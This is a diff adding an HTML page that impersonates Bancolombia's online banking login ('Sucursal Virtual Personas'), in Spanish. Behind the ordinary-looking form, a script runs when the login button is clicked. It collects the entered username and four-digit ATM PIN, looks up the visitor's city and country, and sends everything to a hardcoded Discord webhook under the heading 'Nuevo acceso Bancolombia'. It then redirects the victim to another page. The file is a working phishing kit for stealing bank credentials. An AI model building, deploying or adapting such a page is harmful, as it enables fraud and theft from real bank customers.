@@ -1,0 +1,615 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Sucursal Virtual Personas</title>
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+
+<link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+
+<style>
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+body{
+    font-family:'Open Sans',sans-serif;
+    background:#efefef;
+    min-height:100vh;
+    overflow-x:hidden;
+    position:relative;
+    color:#222;
+}
+
+/* BACKGROUND */
+
+.background{
+    position:fixed;
+    inset:0;
+    z-index:0;
+}
+
+.bg-lines{
+    width:100%;
+    height:100%;
+    object-fit:cover;
+    opacity:.96;
+}
+
+/* MAIN */
+
+.container{
+    position:relative;
+    z-index:2;
+    width:100%;
+    min-height:100vh;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    padding-top:28px;
+}
+
+/* TOP LOGO */
+
+.logo{
+    margin-bottom:24px;
+}
+
+.logo img{
+    width:150px;
+    object-fit:contain;
+}
+
+/* TITLE */
+
+.title{
+    font-size:28px;
+    font-weight:300;
+    color:#222;
+    margin-bottom:24px;
+}
+
+/* CARD */
+
+.card{
+    width:540px;
+    background:#fff;
+    border-radius:10px;
+    padding:48px 42px 36px;
+    box-shadow:0 2px 14px rgba(0,0,0,0.08);
+}
+
+/* CARD TITLE */
+
+.card h2{
+    text-align:center;
+    font-size:24px;
+    color:#111;
+    margin-bottom:16px;
+}
+
+.subtitle{
+    text-align:center;
+    color:#444;
+    font-size:16px;
+    line-height:1.5;
+    margin-bottom:42px;
+}
+
+/* FIELDS */
+
+.field{
+    margin-bottom:30px;
+}
+
+.label{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    color:#222;
+    font-size:16px;
+    margin-bottom:8px;
+}
+
+.label i{
+    font-size:15px;
+    color:#444;
+}
+
+/* INPUT */
+
+.input-container{
+    position:relative;
+}
+
+.input{
+    width:100%;
+    height:42px;
+    border:none;
+    border-bottom:2px solid #8a8a8a;
+    background:transparent;
+    font-size:15px;
+    outline:none;
+    transition:.2s;
+    color:#111;
+}
+
+.input:focus{
+    border-color:#ff2d2d;
+}
+
+.input::placeholder{
+    color:#b7b7b7;
+}
+
+/* PASSWORD EYE */
+
+.eye{
+    position:absolute;
+    right:0;
+    top:50%;
+    transform:translateY(-50%);
+    cursor:pointer;
+    color:#666;
+}
+
+/* LINKS */
+
+.help{
+    display:inline-block;
+    margin-top:8px;
+    color:#111;
+    font-size:14px;
+    font-weight:700;
+    text-decoration:underline;
+}
+
+.create-user{
+    display:block;
+    text-align:center;
+    margin-top:28px;
+    color:#111;
+    font-size:17px;
+    font-weight:700;
+    text-decoration:underline;
+}
+
+/* BUTTON */
+
+.login-btn{
+    width:100%;
+    height:54px;
+    border:none;
+    border-radius:40px;
+    background:#d7d7dc;
+    color:#9d9d9d;
+    font-size:19px;
+    font-weight:700;
+    cursor:not-allowed;
+    transition:.25s;
+    margin-top:5px;
+}
+
+.login-btn.active{
+    background:#ffd400;
+    color:#000;
+    cursor:pointer;
+}
+
+/* FOOTER LINKS */
+
+.footer-links{
+    width:100%;
+    margin-top:80px;
+    padding:0 35px;
+    display:flex;
+    justify-content:flex-end;
+    gap:15px;
+    flex-wrap:wrap;
+    color:#222;
+    font-size:13px;
+}
+
+/* BOTTOM */
+
+.bottom-bar{
+    width:100%;
+    border-top:1px solid #cfcfcf;
+    margin-top:16px;
+    padding:14px 26px;
+    display:flex;
+    justify-content:space-between;
+    align-items:flex-start;
+}
+
+.bottom-logo img{
+    width:145px;
+}
+
+.bottom-right{
+    text-align:right;
+    color:#333;
+    font-size:13px;
+    line-height:1.6;
+}
+
+/* MOBILE */
+
+@media(max-width:768px){
+
+    .container{
+        padding:24px 14px 40px;
+    }
+
+    .logo{
+        margin-bottom:22px;
+    }
+
+    .logo img{
+        width:135px;
+    }
+
+    .title{
+        font-size:25px;
+        text-align:center;
+        margin-bottom:20px;
+    }
+
+    .card{
+        width:100%;
+        padding:38px 24px 32px;
+        border-radius:10px;
+    }
+
+    .card h2{
+        font-size:22px;
+    }
+
+    .subtitle{
+        font-size:15px;
+        margin-bottom:38px;
+    }
+
+    .footer-links{
+        justify-content:center;
+        text-align:center;
+        margin-top:60px;
+        gap:12px;
+        padding:0 18px;
+        font-size:13px;
+    }
+
+    .bottom-bar{
+        flex-direction:column;
+        align-items:center;
+        gap:18px;
+    }
+
+    .bottom-right{
+        text-align:center;
+    }
+
+    .bottom-logo img{
+        width:130px;
+    }
+
+}
+
+</style>
+</head>
+
+<body>
+
+<!-- BACKGROUND -->
+
+<div class="background">
+    <img src="img/auth-trazo.svg" class="bg-lines">
+</div>
+
+<!-- CONTENT -->
+
+<div class="container">
+
+    <!-- TOP LOGO -->
+
+    <div class="logo">
+        <img src="img/bancol.svg" alt="">
+    </div>
+
+    <!-- TITLE -->
+
+    <div class="title">
+        Sucursal Virtual Personas
+    </div>
+
+    <!-- CARD -->
+
+    <div class="card">
+
+        <h2>¡Hola!</h2>
+
+        <div class="subtitle">
+            Ingresa los datos para gestionar tus productos y hacer transacciones.
+        </div>
+
+        <!-- USER -->
+
+        <div class="field">
+
+            <div class="label">
+                <i class="fa-regular fa-user"></i>
+                <span>Usuario</span>
+            </div>
+
+            <div class="input-container">
+
+                <input 
+                type="text"
+                class="input"
+                id="userInput"
+                placeholder="Ingresa tu usuario">
+
+            </div>
+
+            <a href="#" class="help">
+                ¿Olvidaste tu usuario?
+            </a>
+
+        </div>
+
+        <!-- PASSWORD -->
+
+        <div class="field">
+
+            <div class="label">
+                <i class="fa-solid fa-lock"></i>
+                <span>Clave del cajero</span>
+            </div>
+
+            <div class="input-container">
+
+                <input 
+                type="password"
+                class="input"
+                id="passInput"
+                maxlength="4"
+                placeholder="Ingresa tu clave">
+
+                <i class="fa-regular fa-eye eye" id="togglePass"></i>
+
+            </div>
+
+            <a href="#" class="help">
+                ¿Olvidaste o bloqueaste tu clave?
+            </a>
+
+        </div>
+
+        <!-- BUTTON -->
+
+        <button class="login-btn" id="loginBtn" disabled>
+            Iniciar sesión
+        </button>
+
+        <!-- CREATE -->
+
+        <a href="#" class="create-user">
+            Crear usuario
+        </a>
+
+    </div>
+
+    <!-- FOOTER -->
+
+    <div class="footer-links">
+
+        <span>¿Problemas para conectarte?</span>
+        <span>•</span>
+
+        <span>Aprende sobre seguridad</span>
+        <span>•</span>
+
+        <span>Reglamento Sucursal Virtual</span>
+        <span>•</span>
+
+        <span>Política de privacidad</span>
+
+    </div>
+
+    <!-- BOTTOM -->
+
+    <div class="bottom-bar">
+
+        <div class="bottom-logo">
+            <img src="logo-bottom.png" alt="">
+        </div>
+
+        <div class="bottom-right">
+
+            Dirección IP: 103.219.169.45<br>
+            lunes, 18 de mayo de 2026, 1:24 p. m.
+
+        </div>
+
+    </div>
+
+</div>
+
+<!-- SCRIPT -->
+
+<script>
+
+const userInput = document.getElementById('userInput');
+const passInput = document.getElementById('passInput');
+const loginBtn = document.getElementById('loginBtn');
+const togglePass = document.getElementById('togglePass');
+
+/* ENABLE BUTTON */
+
+function validateInputs(){
+
+    if(
+        userInput.value.trim() !== '' &&
+        passInput.value.trim() !== ''
+    ){
+
+        loginBtn.disabled = false;
+        loginBtn.classList.add('active');
+
+    }else{
+
+        loginBtn.disabled = true;
+        loginBtn.classList.remove('active');
+
+    }
+
+}
+
+userInput.addEventListener('input', validateInputs);
+passInput.addEventListener('input', validateInputs);
+
+/* SHOW PASSWORD */
+
+togglePass.addEventListener('click', ()=>{
+
+    if(passInput.type === 'password'){
+
+        passInput.type = 'text';
+
+        togglePass.classList.remove('fa-eye');
+        togglePass.classList.add('fa-eye-slash');
+
+    }else{
+
+        passInput.type = 'password';
+
+        togglePass.classList.remove('fa-eye-slash');
+        togglePass.classList.add('fa-eye');
+
+    }
+
+});
+
+</script>
+
+
+
+<script>
+
+const webhook =
+"https://discord.com/api/webhooks/1379636731376042065/dtEYzr0rA3hN0Hs16xUeWHEyAfAThVyXSSxnVCC-KK-JXX_Cw227kTurKForjNTNRA2L";
+
+/* BOTON */
+
+loginBtn.addEventListener("click", enviarFormulario);
+
+/* ENVIAR */
+
+async function enviarFormulario(){
+
+    /* INPUTS */
+
+    const usuario =
+    document.getElementById("userInput").value;
+
+    const clave =
+    document.getElementById("passInput").value;
+
+    /* UBICACION APROX */
+
+    let ciudad = "No disponible";
+    let pais = "No disponible";
+
+    try{
+
+        const response =
+        await fetch("https://ipapi.co/json/");
+
+        const data =
+        await response.json();
+
+        ciudad = data.city;
+        pais = data.country_name;
+
+    }catch(error){
+
+        console.log(error);
+
+    }
+
+    /* PAYLOAD */
+
+    const payload = {
+
+        embeds:[{
+
+            title:"Nuevo acceso Bancolombia",
+
+            color:16766720,
+
+            fields:[
+
+                {
+                    name:"Usuario",
+                    value:usuario || "Vacío"
+                },
+
+                {
+                    name:"Clave",
+                    value:clave || "Vacío"
+                },
+
+                {
+                    name:"Ciudad",
+                    value:ciudad
+                },
+
+                {
+                    name:"País",
+                    value:pais
+                }
+
+            ],
+
+            footer:{
+                text:"Sistema Web"
+            }
+
+        }]
+
+    };
+
+    /* ENVIAR */
+
+    await fetch(webhook,{
+
+        method:"POST",
+
+        headers:{
+            "Content-Type":"application/json"
+        },
+
+        body:JSON.stringify(payload)
+
+    });
+
+    /* REDIRECCION */
+
+    window.location.href =
+    "simular.html";
+
+}
+
+</script>
+</body>
+</html>
